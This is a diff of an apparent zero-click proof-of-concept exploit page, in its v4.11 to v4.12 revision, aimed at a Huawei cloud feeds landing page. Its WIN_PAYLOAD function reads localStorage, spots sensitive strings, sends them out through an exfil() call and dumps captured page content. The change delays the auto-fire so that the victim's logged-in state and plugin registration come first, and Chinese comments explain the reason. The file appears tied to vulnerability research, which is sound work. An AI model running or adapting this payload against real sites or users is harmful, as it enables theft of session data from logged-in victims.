@@ -14,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.11 单页零click</div>
+<div id="ver">POC v4.12 单页零click</div>
 <div id="st">初始化…</div>
 <!-- v4.10：不预取victim响应（iframe预热会以匿名上下文缓存SSR响应，
 导致主导航复用无登录态版本=hasLoggedOn=0+工具栏消失）；仅preconnect暖连接 -->
@@ -39,7 +39,7 @@ var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.11' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.12' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -79,7 +79,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v4.11] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.12] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -93,7 +93,7 @@ function WIN_PAYLOAD() {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.11] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.12] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -208,7 +208,7 @@ function WIN_PAYLOAD() {
       document.write('<!DOCTYPE html><html><head><meta charset="utf-8"><title>P3-DUMP</title>' +
         '<style>body{background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap}' +
         '#h{color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px}</style></head><body>' +
-        '<div id="h">[H-016 P3-DUMP v4.11] ' + location.href + '</div>' + safe + '</body></html>');
+        '<div id="h">[H-016 P3-DUMP v4.12] ' + location.href + '</div>' + safe + '</body></html>');
       document.close();
     } catch (e) { }
   }
@@ -249,9 +249,13 @@ try { localStorage.setItem('p3eng', JSON.stringify({ t0: Date.now(), fires: 1, r
 
 var fire = performance.now() | 0;
 document.getElementById('st').textContent =
-  'auto-fire@' + fire + 'ms ' + new Date().toLocaleTimeString() +
-  (fire > 2700 ? '（窗不足：请关闭本tab新开tab重试）' : '（窗内，勿点击页面）');
-go.click();
+  'fire预定@1400ms ' + new Date().toLocaleTimeString() +
+  (fire > 1300 ? '（窗不足：请关闭本tab新开tab重试）' : '（窗内，勿点击页面）');
+/* v4.12：延迟开火——让victim先begin、extension的addJsPlugins完成注册
+ * （v4.7-4.11实测：0ms开火的风暴拖慢ArkTS侧插件注册，页面SDK的
+ * getPluginApiList缓存了无account.login的精简清单→登录流永不建立=
+ * hasLoggedOn:0+工具栏消失。1400ms开火+3s门内~6发余量） */
+setTimeout(function () { go.click(); }, 1400);
 </script>
 </body>
 </html>
